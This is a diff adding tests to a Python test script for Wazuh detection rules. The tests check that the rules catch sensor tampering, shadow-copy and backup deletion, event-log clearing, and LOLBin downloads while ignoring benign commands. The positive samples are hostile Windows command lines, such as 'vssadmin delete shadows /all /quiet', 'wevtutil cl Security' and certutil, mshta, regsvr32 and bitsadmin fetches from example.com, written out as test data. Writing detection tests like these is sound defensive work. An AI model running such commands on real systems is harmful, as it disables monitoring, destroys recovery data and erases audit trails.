@@ -104,6 +104,53 @@ check(matches(100520, "win.eventdata.targetImage", r"C:\\Windows\\System32\\lsas
 check(not matches(100520, "win.eventdata.sourceImage", r"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe"), "100520 exclusion works with doubled backslashes")
 check(matches(100533, "win.eventdata.targetObject", r"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\DisableAntiSpyware"), "100533 matches doubled backslashes")
 
+# ---- Phase 4 detections: positive and negative command lines
+CMD = "win.eventdata.commandLine"
+PHASE4 = {
+    100570: (["sc stop Sysmon64", "sc.exe config Sysmon64 start= disabled", "sc delete WazuhSvc", "net stop WazuhSvc",
+              "fltmc unload SysmonDrv", "sysmon64 -u force", "cmd /c echo sc stop Sysmon64",
+              r"sc \\REXY stop Sysmon64", "powershell -c Stop-Service -Name WazuhSvc -Force"],
+             ["sc query Sysmon64", "sc stop Spooler", "fltmc filters", "sysmon64 -c config.xml", "net start WazuhSvc"]),
+    100575: (["vssadmin delete shadows /all /quiet", "vssadmin.exe Delete Shadows /For=C:", "wmic shadowcopy delete",
+              "wmic /namespace:\\\\root\\cimv2 path win32_shadowcopy where x shadowcopy delete",
+              "wbadmin delete catalog -quiet", "bcdedit /set {default} recoveryenabled No",
+              "bcdedit /set {default} bootstatuspolicy ignoreallfailures",
+              "powershell Get-WmiObject Win32_ShadowCopy | Remove-WmiObject"],
+             ["vssadmin list shadows", "wbadmin start backup", "bcdedit /enum", "wmic shadowcopy list"]),
+    100576: (["wevtutil cl Security", "wevtutil.exe clear-log System", "powershell Clear-EventLog -LogName Application",
+              "powershell Remove-EventLog -LogName HomeSocTest"],
+             ["wevtutil qe Security /c:5", "wevtutil sl Microsoft-Windows-PowerShell/Operational /ms:67108864",
+              "powershell Get-EventLog -LogName System -Newest 5"]),
+    100580: (["certutil -urlcache -split -f http://example.com/x.txt x.txt", "certutil.exe /urlcache /f https://e.x/a a",
+              "certutil -verifyctl -split -f http://example.com/x", "mshta http://example.com/a.hta",
+              'mshta "javascript:a=1;close()"', "mshta.exe vbscript:Execute(\"x\")",
+              "regsvr32 /s /n /u /i:http://example.com/a.sct scrobj.dll", "regsvr32.exe /u /n /s scrobj.dll",
+              'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication ";alert(1)',
+              "bitsadmin /transfer job /download /priority high http://e.x/a C:\\Temp\\a.exe"],
+             ["certutil -hashfile x.exe SHA256", "certutil -decode a.b64 a.txt", "mshta C:\\Apps\\local.hta",
+              "regsvr32 /s C:\\Windows\\System32\\vbscript.dll", "rundll32.exe shell32.dll,Control_RunDLL",
+              "bitsadmin /list"]),
+}
+for rid, (pos, neg) in PHASE4.items():
+    for value in pos:
+        check(matches(rid, CMD, value), f"{rid} matches {value!r}")
+    for value in neg:
+        check(not matches(rid, CMD, value), f"{rid} ignores {value!r}")
+check(matches(100577, "win.eventdata.scriptBlockText", "Clear-EventLog -LogName Security"), "100577 matches Clear-EventLog in a script block")
+check(not matches(100577, "win.eventdata.scriptBlockText", "Get-EventLog -LogName Security -Newest 5"), "100577 ignores Get-EventLog")
+check(matches(100571, "win.eventdata.state", "Stopped") and not matches(100571, "win.eventdata.state", "Started"),
+      "100571 fires on Sysmon Stopped, not Started")
+# 100531: only an ADDED exclusion. The rule used to read the whole message, which also
+# names the path when an exclusion is removed (then it is in the old value).
+check([f.get("name") for f in by_id[100531].iter("field")] == ["win.eventdata.newValue"],
+      "100531 checks only the new value of event 5007")
+check(matches(100531, "win.eventdata.newValue", r"HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\x = 0x0"),
+      "100531 matches an exclusion in the new value")
+check(not matches(100531, "win.eventdata.newValue", r"HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Features\\TamperProtection = 0x5"),
+      "100531 ignores other Defender settings")
+check(all(int(r.get("level")) >= 12 for r in by_id.values() if "sensor_tampering" in "".join(
+    (g.text or "") for g in r.iter("group")) or r.get("id") in ("100573", "100574")), "sensor tampering rules are level 12+")
+
 # 100520: exclusions are anchored to the real full path, not just the file name.
 SRC = "win.eventdata.sourceImage"
 for path in (r"C:\Users\x\svchost.exe", r"C:\Users\bob\Downloads\svchost.exe", r"C:\\Users\\bob\\Downloads\\svchost.exe",
